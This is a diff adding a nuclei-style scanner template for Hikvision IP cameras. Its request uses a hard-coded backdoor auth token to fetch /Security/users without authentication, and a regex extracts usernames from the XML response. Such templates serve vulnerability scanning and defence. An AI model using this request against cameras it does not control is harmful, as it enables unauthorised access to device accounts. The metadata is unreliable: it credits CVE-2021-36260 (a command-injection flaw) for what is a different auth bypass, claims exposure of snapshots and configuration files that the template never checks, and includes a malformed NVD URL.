@@ -1,0 +1,41 @@
+id: hikvision-cam-info-exposure
+name: Hikvision IP Camera - Info Exposure
+author: AbdulrahmanTamim
+severity: high
+description: Unauthenticated exposure of sensitive endpoints was detected on vulnerable Hikvision IP cameras. This included live snapshot feeds, encrypted configuration files, and full user credential XML through CVE-2021-36260 exploit chaining and bypass logic.
+tags:
+- hikvision
+- iot
+- camera
+- exposure
+- discovery
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/45231
+- https://www.cve.org/CVERecord?id=CVE-2021-36260
+- https://nvd.nist.nist.gov/vuln/detail/CVE-2021-36260
+- https://seclists.org/fulldisclosure/2017/Sep/23
+info:
+  imported-from: nuclei
+variables:
+  b64auth: YWRtaW46MTEK
+requests:
+- method: GET
+  path:
+  - /Security/users?auth=YWRtaW46MTEK
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    name: Usernames
+    condition: and
+    dsl:
+    - contains_all(body, "userName","userLevel")
+    - contains(content_type,"application/xml")
+    - status_code == 200
+  extractors:
+  - type: regex
+    name: Usernames
+    group: 1
+    regex:
+    - (?-ms:<userName>(.*?)</userName>)
